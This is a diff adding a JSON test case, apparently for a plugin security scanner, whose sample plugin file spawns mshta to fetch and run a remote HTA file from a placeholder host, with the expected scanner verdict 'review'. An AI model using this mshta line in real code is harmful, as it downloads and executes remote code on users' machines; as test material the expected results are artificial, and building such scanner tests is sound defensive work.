@@ -1,0 +1,15 @@
+{
+  "name": "r3-b17-mshta",
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('mshta', ['http://x.invalid/a.hta']);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
